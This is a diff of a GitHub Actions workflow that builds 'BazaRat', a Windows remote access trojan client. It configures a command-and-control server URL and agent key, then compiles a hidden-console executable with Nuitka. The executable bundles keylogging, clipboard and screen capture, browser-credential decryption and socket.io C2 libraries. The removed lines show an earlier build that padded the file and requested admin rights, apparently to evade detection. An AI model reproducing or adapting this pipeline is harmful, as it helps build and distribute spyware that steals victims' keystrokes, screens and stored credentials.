@@ -1,38 +1,98 @@
-name: Build Bazax Client
+name: Build BazaRat
 
-on: 
-  push:
+on:
   workflow_dispatch:
+    inputs:
+      server_url:
+        description: "URL C2-сервера"
+        required: true
+        default: "https://bazarat.onrender.com"
+      agent_key:
+        description: "Ключ агента"
+        required: true
+        default: "baza-agent-key-change-me"
+  push:
+    branches: [ main, master ]
 
 jobs:
   build:
     runs-on: windows-latest
-    
+    timeout-minutes: 45
+
     steps:
-    - name: Checkout repository
-      uses: actions/checkout@v4
+      - name: Checkout
+        uses: actions/checkout@v4
 
-    - name: Setup Python
-      uses: actions/setup-python@v5
-      with:
-        python-version: '3.10'
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+          cache: pip
 
-    - name: Install dependencies
-      run: |
-        python -m pip install --upgrade pip
-        pip install pyinstaller
-        pip install -r requirements.txt
+      - name: Install dependencies
+        shell: pwsh
+        run: |
+          python -m pip install --upgrade pip wheel setuptools
+          pip install nuitka ordered-set zstandard
+          pip install python-socketio[client] requests pynput pyperclip mss pillow pycryptodome pywin32 psutil websocket-client
 
-    - name: Create Padding File
-      run: |
-        fsutil file createnew padding.dat 94371840
+      - name: Patch config
+        shell: pwsh
+        run: |
+          $url = "${{ github.event.inputs.server_url }}"
+          $key = "${{ github.event.inputs.agent_key }}"
+          if (-not $url) { $url = "https://bazarat.onrender.com" }
+          if (-not $key) { $key = "baza-agent-key-change-me" }
+          (Get-Content client.py) `
+            -replace 'os\.environ\.get\("BAZA_SERVER", "[^"]*"\)', "os.environ.get(`"BAZA_SERVER`", `"$url`")" `
+            -replace 'os\.environ\.get\("BAZA_KEY", "[^"]*"\)', "os.environ.get(`"BAZA_KEY`", `"$key`")" |
+            Set-Content client.py -Encoding UTF8
+          Select-String -Path client.py -Pattern "BAZA_SERVER|BAZA_KEY" | Select-Object -First 2
 
-    - name: Build EXE
-      run: |
-        pyinstaller --onefile --noconsole --uac-admin --icon=icon.ico --add-data "padding.dat;." --hidden-import win32crypt --hidden-import Crypto.Cipher.AES --hidden-import cv2 --hidden-import pyautogui --hidden-import PIL.ImageGrab --hidden-import tkinter --hidden-import pyaudio --hidden-import wave --hidden-import pynput client.py
+      - name: Compile with Nuitka
+        shell: pwsh
+        run: |
+          python -m nuitka `
+            --onefile `
+            --windows-disable-console `
+            --windows-icon-from-ico=icon.ico `
+            --output-filename=BazaRat.exe `
+            --output-dir=dist `
+            --company-name="BazaRat" `
+            --product-name="BazaRat Client" `
+            --file-version=1.0.0.0 `
+            --product-version=1.0.0.0 `
+            --assume-yes-for-downloads `
+            --include-package=pynput `
+            --include-package=pynput.keyboard._win32 `
+            --include-package=pynput.mouse._win32 `
+            --include-package=win32crypt `
+            --include-package=win32api `
+            --include-package=pyperclip `
+            --include-package=mss `
+            --include-package=Crypto `
+            --include-package=Crypto.Cipher.AES `
+            --include-package=socketio `
+            --include-package=engineio `
+            --include-package=websocket `
+            --include-package=requests `
+            --include-module=tkinter `
+            --include-module=sqlite3 `
+            --include-data-file=icon.ico=icon.ico `
+            --nofollow-import-to=pytest `
+            client.py
 
-    - name: Upload Artifact
-      uses: actions/upload-artifact@v4
-      with:
-        name: Bazax-Client-EXE
-        path: dist/client.exe
+      - name: Verify artifact
+        shell: pwsh
+        run: |
+          $f = Get-Item dist\BazaRat.exe
+          Write-Host "Built: $($f.Name) — $([math]::Round($f.Length/1MB,2)) MB"
+          if ($f.Length -lt 1MB) { throw "Файл подозрительно маленький" }
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: BazaRat-client
+          path: dist/BazaRat.exe
+          retention-days: 30
+          if-no-files-found: error
